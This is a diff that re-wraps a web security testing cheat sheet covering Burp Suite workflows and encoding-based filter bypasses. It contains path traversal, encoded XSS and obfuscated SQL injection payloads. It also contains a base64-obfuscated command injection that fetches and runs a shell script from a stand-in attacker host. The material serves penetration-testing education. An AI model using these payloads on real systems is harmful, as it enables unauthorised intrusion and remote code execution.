@@ -8,11 +8,15 @@ Rapid reference for essential web application security testing techniques.
 
 ### Targeted scanning (Burp)
 
-Use when time-constrained, when one endpoint is suspicious, or for large apps. Burp Proxy → HTTP History → right-click request → "Do active scan" → choose `All except time-based detection`. Review findings as they arrive.
+Use when time-constrained, when one endpoint is suspicious, or for large apps.
+Burp Proxy → HTTP History → right-click request → "Do active scan" → choose `All
+except time-based detection`. Review findings as they arrive.
 
 ### Scan selected insertion point
 
-For non-standard data structures: delimited values (`user:token`, `id|role`), JSON in headers/cookies, base64-with-internal-structure. Send to Repeater → highlight only the inner field → right-click → "Scan selected insertion point".
+For non-standard data structures: delimited values (`user:token`, `id|role`),
+JSON in headers/cookies, base64-with-internal-structure. Send to Repeater →
+highlight only the inner field → right-click → "Scan selected insertion point".
 
 ```http
 Cookie: session=wiener:AbCdEfGh...
@@ -23,17 +27,27 @@ Cookie: session=wiener:AbCdEfGh...
 
 ## Encoding Techniques
 
-**URL** — `space=%20|+ <=%3C >=%3E '=%27 "=%22 /=%2F \=%5C ;=%3B &=%26`. Double-encode `%2F → %252F` when filter decodes once. Path traversal: `../../../etc/passwd` blocked → `..%2f..%2f..%2fetc%2fpasswd` blocked → `..%252f..%252fetc%252fpasswd` often passes.
+**URL** — `space=%20|+ <=%3C >=%3E '=%27 "=%22 /=%2F \=%5C ;=%3B &=%26`.
+Double-encode `%2F → %252F` when filter decodes once. Path traversal:
+`../../../etc/passwd` blocked → `..%2f..%2f..%2fetc%2fpasswd` blocked →
+`..%252f..%252fetc%252fpasswd` often passes.
 
-**HTML** — `<=&lt;|&#60;|&#x3C; >=&gt;|&#62;|&#x3E; "=&quot;|&#34; '=&#39;|&apos; &=&amp;`. XSS encoded: `<img src=x onerror=&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;>` runs `alert(1)`.
+**HTML** — `<=&lt;|&#60;|&#x3C; >=&gt;|&#62;|&#x3E; "=&quot;|&#34;
+'=&#39;|&apos; &=&amp;`. XSS encoded: `<img src=x
+onerror=&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;>` runs `alert(1)`.
 
-**XML entities** (SQL keyword bypass in XML body): `1 &#85;NION &#83;ELECT NULL` or `1 &#x55;NION &#x53;ELECT NULL`.
+**XML entities** (SQL keyword bypass in XML body): `1 &#85;NION &#83;ELECT NULL`
+or `1 &#x55;NION &#x53;ELECT NULL`.
 
-**JS Unicode** (`\uXXXX`): `<script>alert(1)</script>`. Use in JS-string contexts.
+**JS Unicode** (`\uXXXX`): `<script>alert(1)</script>`. Use in JS-string
+contexts.
 
-**SQL hex / CHAR()**: `WHERE username=0x61646d696e` or `WHERE username=CHAR(97,100,109,105,110)`. Bypass quote/keyword filters.
+**SQL hex / CHAR()**: `WHERE username=0x61646d696e` or `WHERE
+username=CHAR(97,100,109,105,110)`. Bypass quote/keyword filters.
 
-**Base64**: `echo -n payload | base64` / `base64 -d`. Useful for JWTs and chained obfuscation: `; echo Y3VybCBhdHRhY2tlci5jb20vc2hlbGwuc2gK | base64 -d | bash`.
+**Base64**: `echo -n payload | base64` / `base64 -d`. Useful for JWTs and
+chained obfuscation: `; echo Y3VybCBhdHRhY2tlci5jb20vc2hlbGwuc2gK | base64 -d |
+bash`.
 
 ---
 
@@ -45,11 +59,15 @@ Cookie: session=wiener:AbCdEfGh...
 - Thorough: `Audit checks → All`
 - Custom (XSS focus): `Cross-site scripting (reflected/stored/DOM)` only
 
-**Collaborator**: Burp menu → Burp Collaborator client → "Copy to clipboard" → paste into payload → "Poll now" → review HTTP/DNS interactions. Exfil format: `?c=<data>` in URL.
+**Collaborator**: Burp menu → Burp Collaborator client → "Copy to clipboard" →
+paste into payload → "Poll now" → review HTTP/DNS interactions. Exfil format:
+`?c=<data>` in URL.
 
-**Repeater**: Ctrl/Cmd-R send-to-repeater, Ctrl-Space send. Right-click in request body → "Scan" or "Scan selected insertion point".
+**Repeater**: Ctrl/Cmd-R send-to-repeater, Ctrl-Space send. Right-click in
+request body → "Scan" or "Scan selected insertion point".
 
-**Decoder**: paste data → choose URL/HTML/Base64/Hex/Gzip → encode/decode (chain operations).
+**Decoder**: paste data → choose URL/HTML/Base64/Hex/Gzip → encode/decode (chain
+operations).
 
 ---
 
@@ -57,7 +75,9 @@ Cookie: session=wiener:AbCdEfGh...
 
 ### Recon (15 min)
 
-Authentication (login/registration/reset), search, user-generated content (comments/posts), file upload, admin panel (`/admin`, `/administrator`), APIs (browser network tab), profile/account settings.
+Authentication (login/registration/reset), search, user-generated content
+(comments/posts), file upload, admin panel (`/admin`, `/administrator`), APIs
+(browser network tab), profile/account settings.
 
 ### Vulnerability sweep (30 min)
 
@@ -134,9 +154,13 @@ CSRF          : check token presence + validation + SameSite + method downgrade
 
 ## Decision Trees
 
-**Targeted scan?** Time pressure / known suspicious endpoint / large app / not testing everything → yes.
-**"Scan selected insertion point"?** Delimited value / JSON in header-cookie / base64 with structure / non-standard format → yes.
-**Encoding to try?** URL param → URL. HTML body → entities. JS string → Unicode. XML keyword filter → XML entities. SQL quote filter → hex / CHAR(). Everything blocked → double-encode or base64.
+**Targeted scan?** Time pressure / known suspicious endpoint / large app / not
+testing everything → yes.
+**"Scan selected insertion point"?** Delimited value / JSON in header-cookie /
+base64 with structure / non-standard format → yes.
+**Encoding to try?** URL param → URL. HTML body → entities. JS string → Unicode.
+XML keyword filter → XML entities. SQL quote filter → hex / CHAR(). Everything
+blocked → double-encode or base64.
 
 ---
 
@@ -167,6 +191,10 @@ SQL XML keyword      : &#85;NION &#83;ELECT  ==  UNION SELECT
 
 ## Resources
 
-- Web Security Academy (essential skills): <https://portswigger.net/web-security/essential-skills>
-- OWASP Testing Guide: <https://owasp.org/www-project-web-security-testing-guide/>
-- [Quick Start](./essential-skills-quickstart.md), [Resources](./essential-skills-resources.md), [Index](./essential-skills-index.md)
+- Web Security Academy (essential skills):
+  <https://portswigger.net/web-security/essential-skills>
+- OWASP Testing Guide:
+  <https://owasp.org/www-project-web-security-testing-guide/>
+- [Quick Start](./essential-skills-quickstart.md),
+  [Resources](./essential-skills-resources.md),
+  [Index](./essential-skills-index.md)
